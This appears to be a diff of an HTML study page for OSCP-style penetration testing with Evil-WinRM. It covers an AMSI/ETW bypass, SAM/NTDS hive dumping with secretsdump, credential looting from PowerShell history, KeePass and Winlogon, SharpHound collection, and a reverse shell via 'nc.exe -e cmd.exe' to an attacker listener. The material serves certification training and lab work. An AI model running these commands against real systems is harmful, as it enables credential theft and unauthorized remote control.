+Dll-Loader -local -path C:\Windows\Temp\SharpSploit.dll
+menu                                                 # new types now tab-complete
+[SharpSploit.Enumeration.Host]::GetProcessList()
+
+# Process injection: shown for recognition only
+# Donut-Loader -process_id 1234 -donutfile ~/payload.bin</code></pre>
+<p class="note"><code>Dll-Loader</code> loads a managed DLL into your session so you can call its static methods. <code>Donut-Loader</code> writes shellcode into another process. You don't need it for OSCP, and it is the feature most likely to trigger EDR.</p>
+</div>
+</div>
+
+<h2 id="ewr-amsi"><code>Bypass-4MSI</code> <span class="tag care">DECIDE FIRST</span></h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">When Bypass-4MSI is and isn't the right move</caption><thead><tr><th>Situation</th><th>Instead of Bypass-4MSI</th><th>If you still use it</th></tr></thead><tbody>
+<tr><td>A script is blocked as malicious content</td><td><code>upload</code> it and run from disk, or use a native check from <a href="privesc.html#windows-privilege-escalation-manual-fallback">manual Windows privesc</a></td><td>Write down why in your notes. The patch only affects your session process.</td></tr>
+<tr><td>You want <code>Invoke-Binary</code> for a .NET tool</td><td><code>upload Tool.exe</code> and run <code>.\Tool.exe args</code></td><td>Run <code>Bypass-4MSI</code>, then <code>menu</code>. Expect Defender to notice.</td></tr>
+<tr><td>Defender isn't running</td><td>Nothing to bypass. Check with <code>Get-MpComputerStatus</code> or <code>nxc smb -M enum_av</code></td><td>Not needed.</td></tr>
+</tbody></table></div>
+<p class="note">How it works: <code>Bypass-4MSI</code> sends randomized PowerShell that patches <code>AmsiScanBuffer</code> and ETW in the remote <code>wsmprovhost.exe</code> process. It isn't persistent and ends with the session. If you run it within about 20 seconds of connecting, it waits first.</p>
+
+<h2 id="ewr-usecases">Use cases</h2>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-usecase-privesc">Privilege-escalation pass</h3>
+<p class="command-context">Evil-WinRM prompt</p>
+<pre><button class="copy" type="button">copy</button><code>whoami /priv; whoami /groups
+services                                     # image paths + whether you can query
+cd C:\Windows\Temp
+upload $TOOLS/winpeas-x64.exe winPEASx64.exe
+upload $TOOLS/privesccheck.ps1 PrivescCheck.ps1
+.\winPEASx64.exe quiet &gt; wp.txt; download C:\Windows\Temp\wp.txt
+. .\PrivescCheck.ps1; Invoke-PrivescCheck</code></pre>
+<p class="note">Read the result next to <a href="privesc.html#windows-privilege-escalation-token-privileges">token privileges</a> and <a href="privesc.html#windows-privilege-escalation-second-pass">the second pass</a>. With <code>SeImpersonatePrivilege</code>, upload a potato and catch the SYSTEM shell in Penelope (<a href="penelope.html#pen-windows-potato">potato upload</a>).</p>
+</div>
+<div class="panel">
+<h3 id="ewr-usecase-backup">SeBackupPrivilege → SAM/SYSTEM or NTDS</h3><section id="ewr-backup-decision"><h4>Choose the source and prove its separate rights</h4><p>SeBackupPrivilege can support backup reads; it does not alone authorize creating a VSS snapshot. Diskshadow needs local Administrator membership or equivalent snapshot rights. First inspect relevant existing readable artifacts and their matching SYSTEM/key material. Choose a new snapshot only when the required source is missing and those rights are confirmed.</p><p><a href="credential-workflows.html#source-choice">Source and rights chooser</a> · <a href="privesc.html#windows-privilege-escalation-sebackup-diskshadow">Snapshot prerequisites</a> · <a href="nxc-modules.html#backup-operator-chain-review">Review the module’s conditional hive, reauthentication and NTDS stages</a>. Confirm each stage and cleanup independently; a returned hive is not completed domain coverage.</p></section><details class="recipe-variants" id="ewr-backup-reference" data-content-status="historical" data-exam-restriction="manual-review" data-current-route="evil-winrm.html#ewr-backup-decision" data-correction="The older shortcut omits separate snapshot rights and the conditional multi-stage module behavior."><summary>Earlier reference — read the correction first</summary><div class="variant-body"><p class="note"><strong>Historical reference.</strong> The older shortcut omits separate snapshot rights and the conditional multi-stage module behavior. <a href="evil-winrm.html#ewr-backup-decision">Use the current procedure</a>.</p>
+<p class="command-context">Evil-WinRM prompt, then Kali</p>
+<pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Member server or workstation: local hashes
+reg save hklm\sam C:\Windows\Temp\sam.save
+reg save hklm\system C:\Windows\Temp\system.save
+download C:\Windows\Temp\sam.save sam.save
+download C:\Windows\Temp\system.save system.save
+# Kali
+impacket-secretsdump -sam sam.save -system system.save LOCAL</code></pre>
+<p class="note">On a DC you also need <code>ntds.dit</code>, which is locked. Take a shadow copy (<code>diskshadow</code>) and copy it out with <code>robocopy /b</code>, then run <code>secretsdump -ntds ntds.dit -system system.save LOCAL</code>. If you have Backup Operators credentials and SMB access, <code>nxc smb $DC -M backup_operator</code> does this remotely (<a href="nxc-modules.html#nav-backup-operator">module card</a>). Delete the saved hives afterwards.</p>
+</div></details>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-usecase-loot">Credential and file loot</h3><div class="table-wrap"><table><caption>Choose a loot source from a clue</caption><thead><tr><th>Clue on this host</th><th>Inspect</th><th>How to classify a finding</th></tr></thead><tbody>
+<tr><td>A user ran administrative commands or a service was configured manually</td><td>That user's PowerShell history and relevant application configuration</td><td>Identify whether a value is a password, token, connection string or placeholder; bind it to the user, service and host before validation.</td></tr>
+<tr><td>KeePass, deployment files or a named application is present</td><td>The observed <code>.kdbx</code>, <code>.config</code>, <code>.xml</code> or <code>.ini</code> path</td><td>A database file is not a recovered password. Determine its producer, protection and intended account; use the matching <a href="credential-workflows.html#artifact-inspection">artifact reader</a>.</td></tr>
+<tr><td><code>cmdkey /list</code> shows a saved target</td><td>Credential Manager entry and target relationship</td><td>The listing shows a stored target, not necessarily plaintext. Check which identity and target it belongs to before testing a capability.</td></tr>
+<tr><td>Autologon is suspected</td><td>Winlogon values</td><td>Correlate username, domain and password fields; empty or stale values are not proof of a usable login.</td></tr>
+</tbody></table></div><p class="note">Use a path tied to the observed user or application when possible. Keep discovered material associated with its source, then validate one selected identity and service using the <a href="credential-workflows.html#dump-record">decision record</a>.</p>
+
+<p class="command-context">Evil-WinRM prompt</p>
+<pre><button class="copy" type="button">copy</button><code>Get-ChildItem C:\Users\*\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt | ForEach-Object { $_.FullName; Get-Content $_ }
+Get-ChildItem C:\Users -Recurse -Include *.kdbx,*.config,*.xml,*.ini,*.txt -ErrorAction SilentlyContinue | Select-Object FullName
+cmdkey /list
+Get-ItemProperty 'HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon' | Select-Object Default*
+download C:\Users\svc\AppData\Roaming\KeePass\db.kdbx db.kdbx</code></pre>
+<p class="note">Validate a credential only for an associated identity on an observed, assigned service (<a href="enumeration.html#credential">credential differential</a>). A <code>cmdkey</code> entry can be used with <code>runas /savecred</code>, but that prompts, so do it from a reverse shell.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-usecase-ad">AD enumeration from the session</h3>
+<p class="command-context">Evil-WinRM prompt</p>
+<pre><button class="copy" type="button">copy</button><code>upload $TOOLS/sharphound/SharpHound.exe
+.\SharpHound.exe -c All --zipfilename bh.zip --ldapusername $U --ldappassword $P
+download C:\Windows\Temp\*_bh.zip
+# PowerView with explicit credentials (avoids the double hop)
+$pw = ConvertTo-SecureString $P -AsPlainText -Force
+$cred = New-Object System.Management.Automation.PSCredential("$DOMAIN\$U", $pw)
+Get-DomainUser -Credential $cred -Server $DC | Select-Object samaccountname</code></pre>
+<p class="note">Collecting from Kali with <code>nxc ldap --bloodhound</code> is usually simpler, and it doesn't put anything on disk. Use the session when LDAP isn't reachable from Kali. Replace <code>$U</code>, <code>$P</code>, <code>$DOMAIN</code> and <code>$DC</code> with literal values: they are Kali variables, not PowerShell ones.</p>
+</div>
+</div>
+<div class="stack">
+<div class="panel">
+<h3 id="ewr-usecase-revshell">Hand off to a reverse shell</h3>
+<p class="command-context">Kali · Bash, then Evil-WinRM prompt</p>
+<pre data-copy-kind="mixed"><button class="copy" type="button">copy</button><code># Kali: listener
+penelope -O -i tun0 -p "$LPORT"
+# Evil-WinRM: same user, interactive console
+upload $TOOLS/nc.exe C:\Windows\Temp\nc.exe
+C:\Windows\Temp\nc.exe -e cmd.exe $LHOST $LPORT
+# Evil-WinRM: different user whose password you know
+upload $TOOLS/runascs.exe RunasCs.exe
+.\RunasCs.exe svc_sql 'Passw0rd!' cmd.exe -r ${LHOST}:${LPORT}</code></pre>
+<p class="note">Hand off when a tool needs a real console, when you need a different user's logon token, or when your WinRM user can't do something an interactive logon can. Replace <code>$LHOST</code>/<code>$LPORT</code> with literal values inside Evil-WinRM.</p>
+</div>
+<div class="panel">
+<h3 id="ewr-usecase-proof">Proof and evidence</h3>
+<p class="command-context">Evil-WinRM prompt · session started with <code>-l</code></p>
+<pre><button class="copy" type="button">copy</button><code>hostname; whoami; ipconfig
+type C:\Users\Administrator\Desktop\proof.txt
+type C:\Users\$env:USERNAME\Desktop\local.txt</code></pre>
+<p class="note">Evil-WinRM is an interactive shell, which is what the proof screenshot needs (<a href="exam.html#proof">proof rules</a>). With <code>-l</code>, the transcript is saved to <code>~/evil-winrm-logs/&lt;YYYYDDMM&gt;/&lt;host&gt;/&lt;HHMMSS&gt;</code>; the date folder is year-day-month. On 3.8+, typed commands also go to <code>~/.evil-winrm/history/</code>. Both may contain passwords, so treat them as loot.</p>
+</div>
+</div>
+
+<h2 id="ewr-alternatives">Other WinRM clients</h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Alternatives to Evil-WinRM</caption><thead><tr><th>Situation</th><th>Use</th><th>Example</th></tr></thead><tbody>
+<tr><td>One command, many hosts</td><td>NetExec</td><td><code>nxc winrm "$IP" -u "$U" -p "$P" -X 'Get-Process'</code></td></tr>
+<tr><td>Dump SAM/LSA over WinRM (admin)</td><td>NetExec</td><td><code>nxc winrm "$IP" -u "$U" -p "$P" --sam --lsa</code></td></tr>
+<tr><td>You're already on a Windows host</td><td><code>winrs</code> / PowerShell remoting</td><td><code>winrs -r:$TGT -u:dom\$U -p:$P cmd</code> · <code>Enter-PSSession -ComputerName $TGT -Credential $cred</code></td></tr>
+<tr><td>Interactive shell needs a TTY or a different user's token</td><td>Reverse shell into Penelope</td><td><a href="#ewr-usecase-revshell">Hand off</a></td></tr>
+</tbody></table></div>
+
+<h2 id="ewr-failure">Failure router</h2>
+<div class="table-wrap"><table class="matrix"><caption class="visually-hidden">Evil-WinRM failure router</caption><thead><tr><th>Symptom</th><th>Likely cause</th><th>Next check</th></tr></thead><tbody>
+<tr><td><code>WinRM::WinRMAuthorizationError</code></td><td>Wrong credentials, <em>or</em> valid credentials without WinRM rights</td><td><code>nxc smb</code> with the same pair. <code>[+]</code> on SMB plus a failure on WinRM means no WinRM right or a filtered local admin token.</td></tr>
+<tr><td><em>Invalid hash format</em></td><td>You passed <code>LM:NT</code> or a hash with extra characters</td><td>Pass only the 32-character NT half.</td></tr>
+<tr><td>Connection refused or timeout</td><td>Port closed, firewall, or HTTPS-only listener</td><td><code>nmap -p5985,5986</code>; add <code>-S</code>; check the pivot route.</td></tr>
+<tr><td>SSL error or empty reply on 5986</td><td>Missing <code>-S</code>, or <code>-P</code> placed before <code>-S</code></td><td><code>-S -P PORT</code> in that order.</td></tr>
+<tr><td><code>GSSAPI</code> / Kerberos errors</td><td>No <code>krb5-user</code>, realm not uppercase, IP instead of FQDN, clock skew, missing or expired ticket</td><td><code>klist</code>, <code>/etc/krb5.conf</code>, <code>/etc/hosts</code>, <code>ntpdate</code>; 4.1 prints <em>Kerberos ticket expired</em> explicitly.</td></tr>
+<tr><td><em>Realm (-r) is required when using ccache file (-K)</em></td><td><code>-K</code> without <code>-r</code></td><td>Add <code>-r DOM.LOCAL</code>.</td></tr>
+<tr><td><em>Check your /etc/hosts file…</em></td><td>Hostname doesn't resolve</td><td>Add the FQDN to <code>/etc/hosts</code>.</td></tr>
+<tr><td><code>ScriptContainedMaliciousContent</code></td><td>AMSI blocked a loaded script</td><td>Upload and run from disk, or <a href="#ewr-amsi">decide on Bypass-4MSI</a>.</td></tr>
+<tr><td><code>Invoke-Binary</code> not recognised</td><td>3.7+ loaders not loaded</td><td><code>Bypass-4MSI</code>, then <code>menu</code>, or upload the binary instead.</td></tr>
+<tr><td>Prompt hangs after a command</td><td>The program waits for input or runs for a long time</td><td>Ctrl-C (answer <em>n</em> to stay connected); rerun with all arguments, as a job, or in a reverse shell.</td></tr>
+<tr><td><em>Access denied</em> reaching another host or the DC</td><td>Double hop</td><td>Explicit <code>-Credential</code>, or run the query from Kali.</td></tr>
+<tr><td>Upload or download fails</td><td>Path typo, permissions, relative path on an old build, Docker without <code>/data</code></td><td>Absolute paths; <code>cd</code> to a writable folder; check the destination exists.</td></tr>
+<tr><td>Session drops after being idle</td><td>Windows shell inactivity timeout (before 4.1)</td><td>Reconnect; upgrade to 4.1 for keepalive.</td></tr>
+<tr><td>Remote path completion warning at start</td><td><code>readline-ext</code> not built (Ruby 3.3+)</td><td>Ignore it, or connect with <code>-N</code>.</td></tr>
+</tbody></table></div>
+
+<h2 id="ewr-sources">Primary sources</h2>
+<ul>
+<li><a href="https://github.com/Hackplayers/evil-winrm">Evil-WinRM repository and README</a> (options, menu commands, Kerberos setup)</li>
+<li><a href="https://github.com/Hackplayers/evil-winrm/blob/master/CHANGELOG.md">Evil-WinRM changelog</a> (version gates above)</li>
+<li><a href="https://www.netexec.wiki/winrm-protocol/">NetExec WinRM protocol</a></li>
+<li><a href="https://learn.microsoft.com/en-us/windows/win32/winrm/installation-and-configuration-for-windows-remote-management">Microsoft: WinRM installation and configuration</a></li>
+<li><a href="https://help.offsec.com/hc/en-us/articles/360040165632-OSCP-Exam-Guide">OSCP+ Exam Guide</a> (restrictions)</li>
+</ul>
+<p class="note">Checked 2026-10-07 against Evil-WinRM 4.1 source, with the v3.3, v3.5, v3.6 and v3.7 tags compared for loader behavior. The help output and option parsing were run locally on 4.1.</p>
+</main>
+<script src="resilience.js"></script><script src="storage.js"></script>
+<script src="scope.js"></script>
+<script src="reference.js"></script>
+<a aria-label="Back to page start" class="back-top" href="#main-content">↑ Page start</a>
+<script src="sitemap.js"></script>
+
+<script src="navigation.js"></script><script src="interface-enhancements.js"></script>
+<script src="copy.js"></script>
+<script src="fill.js"></script>
+<script src="collapse.js"></script>
+<script src="codeface.js"></script>
+</body>
+</html>
